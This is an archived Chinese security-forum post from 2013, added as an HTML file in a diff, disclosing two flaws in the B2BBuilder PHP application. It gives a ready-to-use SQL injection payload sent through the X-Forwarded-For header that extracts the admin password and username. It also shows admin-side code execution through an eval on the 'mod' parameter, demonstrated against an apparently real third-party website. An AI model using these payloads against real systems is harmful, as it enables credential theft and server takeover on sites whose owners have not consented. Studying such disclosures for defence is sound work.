@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【我爱T00LS】B2BBuilder头注入后台任意代码执行</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【我爱T00LS】B2BBuilder头注入后台任意代码执行</h1>
+
+<div class="meta">
+
+作者：newbie0086
+
+<br>
+
+发布时间：2013-09-23 16:25:46
+
+<br>
+
+浏览：5684
+
+&nbsp;&nbsp;
+
+评论：31
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【我爱T00LS】B2BBuilder头注入后台任意代码执行</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-23 16:25:46</span>
+<span class="meta_comments"><a href="articles-24370.html#comments">31</a></span>
+                        <span class="meta_author"><a href="members-profile-6425.html" title="newbie0086" rel="author" class="article-meta-data"><i class="fa fa-user"></i>newbie0086</a></span>
+                        <span class="meta_eyes">5684</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+看到小伙伴们都在B2Bbuilder 我也凑个热闹<br>
+<font color="Red">0x1</font> 头注入<br>
+<br>
+Include/function.php<div id="code0"><pre><code>function getip()<br>
+<br>
+{<br>
+<br>
+if (isset($_SERVER)) {<br>
+<br>
+if (isset($_SERVER['HTTP_X_FORWARDED_FOR'])) {<br>
+<br>
+&nbsp; &nbsp;$realip = $_SERVER['HTTP_X_FORWARDED_FOR'];<br>
+<br>
+} elseif (isset($_SERVER['HTTP_CLIENT_IP'])) {<br>
+<br>
+&nbsp; &nbsp;$realip = $_SERVER['HTTP_CLIENT_IP'];<br>
+<br>
+} else {<br>
+<br>
+&nbsp; &nbsp;$realip = $_SERVER['REMOTE_ADDR'];<br>
+<br>
+}<br>
+<br>
+} else {<br>
+<br>
+if (getenv("HTTP_X_FORWARDED_FOR")) {<br>
+<br>
+&nbsp; &nbsp;$realip = getenv( "HTTP_X_FORWARDED_FOR");<br>
+<br>
+} elseif (getenv("HTTP_CLIENT_IP")) {<br>
+<br>
+&nbsp; &nbsp;$realip = getenv("HTTP_CLIENT_IP");<br>
+<br>
+} else {<br>
+<br>
+&nbsp; &nbsp;$realip = getenv("REMOTE_ADDR");<br>
+<br>
+}<br>
+<br>
+}<br>
+<br>
+return $realip;<br>
+<br>
+}</code></pre></div>明显的头注入。。。。<br>
+<br>
+构造头部测试:<br>
+x-forwarded-for:' and(select 1 from(select count(*),concat((select (select (select concat(0x7e,0x27,password,user,0x27,0x7e) from b2bbuilder_admin limit 0,1)) from information_schema.tables limit 0,1),floor(rand(0)*2))x from information_schema.tables group by x)a) and '1'='1<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309231622633d2c616c1a3e7a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309231622633d2c616c1a3e7a.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font color="Red">0x2</font>后台任意代码执行:admin/module_translations.php<div id="code1"><pre><code>if(empty($_POST))<br>
+<br>
+{<br>
+<br>
+$refer_lang = $_GET['code'] =='en'?'cn':'en';&nbsp; &nbsp; &nbsp; &nbsp; //基本参照语言<br>
+<br>
+$l = $rl = array();echo "start";<br>
+<br>
+@include_once($config['webroot'].'/module/'.$_GET['mod'].'/lang/'.$_GET['code'].'.php');//got milk<br>
+<br>
+@eval('$l =$_LANG_MOD_'.strtoupper($_GET['mod']).';');&nbsp; &nbsp; &nbsp; &nbsp; <br>
+<br>
+@include_once($config['webroot'].'/module/'.$_GET['mod'].'/lang/'.$refer_lang.'.php');<br>
+<br>
+@eval('$rl =$_LANG_MOD_'.strtoupper($_GET['mod']).';');//got milk</code></pre></div>在eval中用;就能分别执行两个命令，访问:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.jjgle.com%2Fadmin%2Fmodule_translations.php%3Fmod%3D" target="_blank">http://www.jjgle.com/admin/module_translations.php?mod=</a>;phpinfo()如图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309231625ac246fee462414ca.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309231625ac246fee462414ca.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/64/25_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6425.html"><span>newbie0086</span></a><span class="posts">14篇文章</span><span class="posts">307篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
